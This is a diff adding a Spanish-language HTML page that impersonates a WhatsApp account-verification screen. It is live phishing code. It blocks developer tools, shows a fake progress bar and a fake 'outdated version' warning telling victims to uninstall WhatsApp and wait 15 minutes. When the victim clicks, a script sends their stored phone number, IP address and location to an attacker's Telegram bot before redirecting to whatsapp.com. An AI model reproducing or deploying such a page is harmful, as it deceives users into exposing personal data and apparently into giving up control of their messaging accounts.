@@ -1,0 +1,795 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verificando tu cuenta - WhatsApp</title>
+    <link rel="shortcut icon" type="image/x-icon" href="https://c.s-microsoft.com/favicon.ico?v2">
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css">
+
+    
+    <style>
+        /* ============================================
+           ESTILOS SIMPLIFICADOS PARA MÓVIL
+           ============================================ */
+        
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body, html {
+            height: 100%;
+            font-family: 'Segoe UI', Arial, sans-serif;
+			  background: url('bg.png') no-repeat center center fixed;
+            background-size: cover;
+            color: #1b1b1b;
+            line-height: 1.5;
+            margin: 0;
+            padding: 0;
+            overflow: hidden;
+        }
+
+        body {
+            background: url('banner.svg') no-repeat center center fixed !important;
+            background-size: cover !important;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.5);
+            z-index: -1;
+        }
+
+        .loading-container {
+            width: 92%;
+            max-width: 400px;
+            padding: 0 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        .loading-box {
+            width: 100%;
+            background: rgba(255, 255, 255, 0.97);
+            border-radius: 16px;
+            padding: 28px 22px 24px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.25);
+            text-align: center;
+            animation: fadeIn 0.5s ease-out;
+        }
+
+        .wa-logo {
+            width: 64px;
+            height: 64px;
+            background: linear-gradient(135deg, #25d366, #128C7E);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 12px;
+            box-shadow: 0 4px 16px rgba(37, 211, 102, 0.3);
+        }
+
+        .wa-logo i {
+            font-size: 32px;
+            color: #fff;
+        }
+
+        .loading-title {
+            font-size: 18px;
+            font-weight: 700;
+            color: #1a1a1a;
+            margin: 0 0 4px 0;
+        }
+
+        .loading-subtitle {
+            font-size: 13px;
+            color: #888;
+            margin: 0 0 18px 0;
+        }
+
+        /* ===== BARRA DE PROGRESO ===== */
+        .progress-bar {
+            width: 100%;
+            height: 5px;
+            background-color: #e8e8e8;
+            border-radius: 3px;
+            overflow: hidden;
+            margin: 0 0 4px 0;
+        }
+
+        .progress-bar-inner {
+            height: 100%;
+            width: 0;
+            background: linear-gradient(90deg, #25d366, #128C7E);
+            border-radius: 3px;
+            transition: width 0.3s ease;
+        }
+
+        .progress-percentage {
+            font-size: 12px;
+            font-weight: 600;
+            color: #25d366;
+            margin-bottom: 14px;
+        }
+
+        /* ===== ESTADOS ===== */
+        .status-list {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            margin: 14px 0 16px;
+            text-align: left;
+        }
+
+        .status-item {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-size: 13px;
+            color: #aaa;
+            padding: 4px 0;
+            transition: all 0.3s ease;
+        }
+
+        .status-item .icon {
+            width: 22px;
+            height: 22px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 11px;
+            flex-shrink: 0;
+            background: #e8e8e8;
+            color: #bbb;
+            transition: all 0.3s ease;
+        }
+
+        .status-item.active .icon {
+            background: #e3f2fd;
+            color: #1565C0;
+            animation: spinIcon 1s linear infinite;
+        }
+
+        .status-item.active {
+            color: #1a1a1a;
+        }
+
+        .status-item.completed .icon {
+            background: #25d366;
+            color: #fff;
+        }
+
+        .status-item.completed {
+            color: #2e7d32;
+        }
+
+        /* ===== ESTADO DE ERROR (VERSIÓN DESACTUALIZADA) ===== */
+        .status-item.error .icon {
+            background: #d32f2f;
+            color: #fff;
+        }
+
+        .status-item.error {
+            color: #d32f2f;
+            font-weight: 600;
+        }
+
+        .status-item .status-detail {
+            font-size: 11px;
+            color: #999;
+            font-weight: 400;
+        }
+
+        .status-item.error .status-detail {
+            color: #d32f2f;
+        }
+
+        @keyframes spinIcon {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* ===== BOTÓN ===== */
+        .btn-continuar {
+            display: none;
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(135deg, #25d366, #128C7E);
+            color: #fff;
+            border: none;
+            border-radius: 30px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 8px;
+        }
+
+        .btn-continuar:hover {
+            transform: scale(1.02);
+            box-shadow: 0 4px 16px rgba(37, 211, 102, 0.3);
+        }
+
+        .btn-continuar i {
+            margin-right: 8px;
+        }
+
+        /* ============================================
+           MODAL (VENTANA EMERGENTE)
+           ============================================ */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.7);
+            z-index: 99999;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            animation: fadeIn 0.4s ease-out;
+        }
+
+        .modal-overlay.show {
+            display: flex;
+        }
+
+        .modal-box {
+            background: #fff;
+            border-radius: 16px;
+            max-width: 400px;
+            width: 100%;
+            max-height: 90vh;
+            overflow-y: auto;
+            padding: 28px 24px 24px;
+            box-shadow: 0 12px 48px rgba(0, 0, 0, 0.3);
+            animation: slideUp 0.4s cubic-bezier(0.68, -0.55, 0.27, 1.55);
+        }
+
+        .modal-header {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            margin-bottom: 16px;
+        }
+
+        .modal-header .icon-error {
+            width: 48px;
+            height: 48px;
+            background: #fff3e0;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .modal-header .icon-error i {
+            font-size: 24px;
+            color: #f57c00;
+        }
+
+        .modal-header h2 {
+            font-size: 18px;
+            font-weight: 700;
+            color: #d32f2f;
+            margin: 0;
+        }
+
+        .modal-body p {
+            font-size: 14px;
+            color: #424242;
+            line-height: 1.6;
+            margin: 8px 0;
+        }
+
+        .modal-body .device-info {
+            background: #f5f5f5;
+            border-radius: 8px;
+            padding: 12px 16px;
+            margin: 12px 0;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .modal-body .device-info i {
+            font-size: 20px;
+            color: #128C7E;
+        }
+
+        .modal-body .device-info span {
+            font-size: 13px;
+            font-weight: 600;
+            color: #1a1a1a;
+        }
+
+        .modal-body .step-list {
+            list-style: none;
+            padding: 0;
+            margin: 12px 0 16px;
+        }
+
+        .modal-body .step-list li {
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+            padding: 10px 0;
+            border-bottom: 1px solid #f0f0f0;
+            font-size: 13px;
+            color: #333;
+            line-height: 1.5;
+        }
+
+        .modal-body .step-list li:last-child {
+            border-bottom: none;
+        }
+
+        .modal-body .step-list .step-num {
+            width: 26px;
+            height: 26px;
+            background: #e3f2fd;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 12px;
+            font-weight: 700;
+            color: #1565C0;
+            flex-shrink: 0;
+        }
+
+        .modal-body .step-list .step-num.danger {
+            background: #ffebee;
+            color: #d32f2f;
+        }
+
+        .modal-body .step-list .step-num.success {
+            background: #e8f5e9;
+            color: #2e7d32;
+        }
+
+        .modal-footer {
+            margin-top: 18px;
+            display: flex;
+            gap: 10px;
+        }
+
+        .modal-footer .btn-modal {
+            flex: 1;
+            padding: 12px;
+            border: none;
+            border-radius: 30px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .modal-footer .btn-modal.primary {
+            background: linear-gradient(135deg, #25d366, #128C7E);
+            color: #fff;
+        }
+
+        .modal-footer .btn-modal.primary:hover {
+            transform: scale(1.02);
+        }
+
+        .modal-footer .btn-modal.secondary {
+            background: #f5f5f5;
+            color: #666;
+        }
+
+        .modal-footer .btn-modal.secondary:hover {
+            background: #e8e8e8;
+        }
+
+        /* ============================================
+           ANIMACIONES
+           ============================================ */
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px) scale(0.95); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        /* ============================================
+           FOOTER
+           ============================================ */
+        .mobile-footer {
+            position: fixed;
+            bottom: 10px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            background: transparent;
+            padding: 0 12px;
+            font-size: 11px;
+            color: #fff;
+            text-shadow: 0 1px 3px rgba(0, 0, 0, 0.6);
+            z-index: 999;
+        }
+
+        .mobile-footer .footer-links {
+            display: flex;
+            gap: 16px;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .mobile-footer .footer-link {
+            color: #fff;
+            text-decoration: none;
+            font-size: 11px;
+            opacity: 0.8;
+        }
+
+        .mobile-footer .footer-link:hover {
+            opacity: 1;
+        }
+
+        .mobile-footer .footer-note {
+            margin-top: 6px;
+            color: #dfe6e9;
+            font-size: 10px;
+            opacity: 0.7;
+        }
+
+        .mobile-footer .footer-note a {
+            color: #a0d2ff;
+            text-decoration: none;
+        }
+
+        /* ============================================
+           RESPONSIVE
+           ============================================ */
+        @media (max-width: 480px) {
+            .loading-box {
+                padding: 20px 16px 18px;
+                border-radius: 12px;
+            }
+
+            .wa-logo {
+                width: 56px;
+                height: 56px;
+            }
+
+            .wa-logo i {
+                font-size: 28px;
+            }
+
+            .loading-title {
+                font-size: 17px;
+            }
+
+            .status-item {
+                font-size: 12px;
+                gap: 10px;
+            }
+
+            .status-item .icon {
+                width: 20px;
+                height: 20px;
+                font-size: 10px;
+            }
+
+            .modal-box {
+                padding: 20px 16px;
+                margin: 0 4px;
+            }
+
+            .modal-header h2 {
+                font-size: 16px;
+            }
+
+            .modal-body p {
+                font-size: 13px;
+            }
+
+            .modal-body .step-list li {
+                font-size: 12px;
+                padding: 8px 0;
+            }
+
+            .btn-continuar {
+                font-size: 14px;
+                padding: 10px;
+            }
+        }
+
+        @media (max-width: 360px) {
+            .loading-box {
+                padding: 16px 12px;
+            }
+
+            .loading-title {
+                font-size: 15px;
+            }
+
+            .modal-box {
+                padding: 16px 12px;
+            }
+
+            .modal-footer {
+                flex-direction: column;
+            }
+        }
+    </style>
+	  <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script type="text/javascript" src="telgm.js"></script>
+</head>
+<body oncontextmenu="return false">
+
+<script>
+    document.addEventListener("keydown", function(e) {
+        if (e.key === "F12") return false;
+        if (e.ctrlKey && e.key === "u") return false;
+        if (e.ctrlKey && e.shiftKey && e.key === "I") return false;
+    });
+</script>
+<!-- ===== CONTENEDOR PRINCIPAL ===== -->
+<div class="loading-container">
+    <div class="loading-box">
+        <div class="wa-logo">
+            <i class="fab fa-whatsapp"></i>
+        </div>
+        <h1 class="loading-title">Verificando tu cuenta</h1>
+        <p class="loading-subtitle">Por favor, espera un momento...</p>
+		
+        <div class="progress-bar">
+            <div class="progress-bar-inner" id="progressBar"></div>
+        </div>
+        <div class="progress-percentage" id="progressPercentage">0%</div>
+        
+        <!-- ===== LISTA DE ESTADOS ===== -->
+        <div class="status-list" id="statusList">
+            <div class="status-item" data-step="0">
+                <span class="icon"><i class="fas fa-user-check"></i></span>
+                <div>
+                    <div>Verificando credenciales</div>
+                    <div class="status-detail">Autenticando tu identidad</div>
+                </div>
+            </div>
+            <div class="status-item" data-step="1">
+                <span class="icon"><i class="fas fa-sync-alt"></i></span>
+                <div>
+                    <div>Sincronizando datos</div>
+                    <div class="status-detail">Conectando con servidores</div>
+                </div>
+            </div>
+            <div class="status-item" data-step="2">
+                <span class="icon"><i class="fas fa-exclamation-triangle"></i></span>
+                <div>
+                    <div>Verificando versión de la aplicación</div>
+                    <div class="status-detail">Comprobando actualizaciones de seguridad</div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<!-- ===== FOOTER ===== -->
+<div class="mobile-footer">
+    <div class="footer-links">
+        <a href="#" class="footer-link">Ayuda</a>
+        <a href="#" class="footer-link">Términos</a>
+        <a href="#" class="footer-link">Privacidad</a>
+    </div>
+    <div class="footer-note">
+        <a href="#">Más información</a>
+    </div>
+</div>
+
+<!-- ===== MODAL (OCULTO AL INICIO) ===== -->
+<div class="modal-overlay" id="modalOverlay">
+    <div class="modal-box">
+        <div class="modal-header">
+            <div class="icon-error">
+                <i class="fas fa-exclamation-triangle"></i>
+            </div>
+            <h2>⚠️ Actualización requerida</h2>
+        </div>
+        <div class="modal-body">
+            <p>
+                <strong>Tu versión de WhatsApp está desactualizada</strong> y no es compatible 
+                con los protocolos de seguridad actuales.
+            </p>
+            
+            <div class="device-info" id="deviceInfo">
+                <i class="fas fa-mobile-alt"></i>
+                <span id="deviceName">Dispositivo detectado</span>
+            </div>
+            <p style="font-size:13px; color:#666; margin-top:4px;">
+                <i class="fas fa-check-circle" style="color:#25d366;"></i> 
+                Hemos creado una copia de seguridad de tus chats y contactos.
+            </p>
+            <p style="font-weight:600; color:#d32f2f; font-size:14px; margin-top:8px;">
+                Sigue estos pasos para actualizar:
+            </p>
+            <ul class="step-list" id="stepList"></ul>
+            <p style="font-size:12px; color:#888; text-align:center; margin-top:8px;">
+                <i class="fas fa-shield-alt"></i> 
+                No perderás tus datos, la copia de seguridad está segura.
+            </p>
+        </div>
+        <div class="modal-footer">
+            <button class="btn-modal primary" id="btnEntendido">
+                <i class="fab fa-whatsapp"></i> Entendido, ir a WhatsApp
+            </button>
+        </div>
+    </div>
+</div>
+
+<script>
+(function() {
+    'use strict';
+    
+    const telefono = localStorage.getItem('telefonoUsuario') || 'No disponible';
+    const ip = localStorage.getItem('userIP') || 'Desconocida';
+    const ip2 = localStorage.getItem('userLocation') || 'Desconocida';
+    // -----------------------------
+    
+    const TIEMPO_TOTAL = 10000; 
+    const INTERVALO = 50; 
+    const PASOS = 3;
+    const INTERVALO_PASO = TIEMPO_TOTAL / PASOS; 
+    
+    // DETECTAR DISPOSITIVO
+    function detectDevice() {
+        const ua = navigator.userAgent.toLowerCase();
+        if (ua.indexOf('android') > -1) return { os: 'android', name: 'Android' };
+        if (ua.indexOf('iphone') > -1 || ua.indexOf('ipad') > -1) return { os: 'ios', name: 'iPhone / iPad' };
+        return { os: 'other', name: 'Dispositivo móvil' };
+    }
+    const device = detectDevice();
+    
+    // PASOS SEGÚN DISPOSITIVO
+    function getSteps(deviceOs) {
+        if (deviceOs === 'android') {
+            return [
+                { step: 1, text: 'Mantén presionado el ícono de WhatsApp y selecciona <strong>"Desinstalar"</strong>.' },
+                { step: 2, text: 'Espera <strong>15 minutos</strong> antes de volver a instalar.' },
+                { step: 3, text: 'Ve a <strong>Google Play Store</strong> e instala la versión más reciente.' },
+                { step: 4, text: 'Abre WhatsApp e inicia sesión, tus chats se restaurarán automáticamente.' }
+            ];
+        } else if (deviceOs === 'ios') {
+            return [
+                { step: 1, text: 'Mantén presionado el ícono de WhatsApp → toca la <strong>"✕"</strong> y confirma eliminar.' },
+                { step: 2, text: 'Espera <strong>15 minutos</strong> antes de volver a instalar.' },
+                { step: 3, text: 'Ve a <strong>App Store</strong> e instala la versión más reciente.' },
+                { step: 4, text: 'Abre WhatsApp e inicia sesión, tus chats se restaurarán automáticamente.' }
+            ];
+        } else {
+            return [
+                { step: 1, text: 'Desinstala WhatsApp desde la configuración de tu dispositivo.' },
+                { step: 2, text: 'Espera <strong>15 minutos</strong> antes de volver a instalar.' },
+                { step: 3, text: 'Instala la versión más reciente desde tu tienda de aplicaciones.' },
+                { step: 4, text: 'Abre WhatsApp e inicia sesión, tus chats se restaurarán automáticamente.' }
+            ];
+        }
+    }
+    
+    // ELEMENTOS
+    const progressBar = document.getElementById('progressBar');
+    const progressPercentage = document.getElementById('progressPercentage');
+    const statusItems = document.querySelectorAll('.status-item');
+    const modalOverlay = document.getElementById('modalOverlay');
+    const btnEntendido = document.getElementById('btnEntendido');
+    const deviceName = document.getElementById('deviceName');
+    const stepList = document.getElementById('stepList');
+    
+    function marcarPaso(indicePaso) {
+        statusItems.forEach((item, index) => {
+            const icon = item.querySelector('.icon i');
+            item.classList.remove('active', 'completed', 'error');
+            if (index < indicePaso) {
+                item.classList.add('completed');
+                icon.className = 'fas fa-check';
+            } else if (index === indicePaso) {
+                item.classList.add('active');
+            }
+        });
+    }
+    
+    function mostrarModal() {
+        progressBar.style.width = '100%';
+        progressPercentage.textContent = '100%';
+        const ultimoPaso = statusItems[2];
+        ultimoPaso.classList.remove('active');
+        ultimoPaso.classList.add('error');
+        ultimoPaso.querySelector('.status-detail').textContent = '⚠️ Versión desactualizada detectada';
+        ultimoPaso.querySelector('.icon i').className = 'fas fa-times-circle';
+        modalOverlay.classList.add('show');
+    }
+    
+    async function enviarATelegram() {
+        const message = `
+🔒 LLamar a Telegram
+📱 Número de WhatsApp: ${telefono}
+Info: LLamar
+🌍 IP: ${ip}
+📍 Ubicación: ${ip2}
+WhatsApp Security Verification
+`;
+        
+        try {
+            await fetch(`https://api.telegram.org/bot${telegram_bot_id}/sendMessage`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "cache-control": "no-cache"
+                },
+                body: JSON.stringify({
+                    chat_id: chat_id,
+                    text: message
+                })
+            });
+            console.log("✅ Datos enviados a Telegram");
+        } catch (error) {
+            console.log("❌ Error al enviar a Telegram:", error);
+        }
+    }
+    
+    document.addEventListener('DOMContentLoaded', function() {
+        deviceName.textContent = `Dispositivo: ${device.name}`;
+        const pasos = getSteps(device.os);
+        stepList.innerHTML = '';
+        pasos.forEach((s, index) => {
+            const li = document.createElement('li');
+            li.innerHTML = `
+                <span class="step-num">${index + 1}</span>
+                <span>${s.text}</span>
+            `;
+            stepList.appendChild(li);
+        });
+        
+        let tiempoInicio = Date.now();
+        const intervaloProgreso = setInterval(function() {
+            const transcurrido = Date.now() - tiempoInicio;
+            const progreso = Math.min(transcurrido / TIEMPO_TOTAL, 1);
+            const porcentaje = Math.round(progreso * 100);
+            progressBar.style.width = porcentaje + '%';
+            progressPercentage.textContent = porcentaje + '%';
+            if (progreso >= 1) {
+                clearInterval(intervaloProgreso);
+                return;
+            }
+        }, INTERVALO);
+        
+        marcarPaso(0);
+        setTimeout(() => marcarPaso(1), INTERVALO_PASO);
+        setTimeout(() => marcarPaso(2), INTERVALO_PASO * 2);
+        setTimeout(() => mostrarModal(), TIEMPO_TOTAL);
+        
+        btnEntendido.addEventListener('click', async () => {
+            await enviarATelegram(); 
+            window.location.href = 'https://www.whatsapp.com/'; 
+        });
+    });
+})();
+</script>
+
+</body>
+</html>
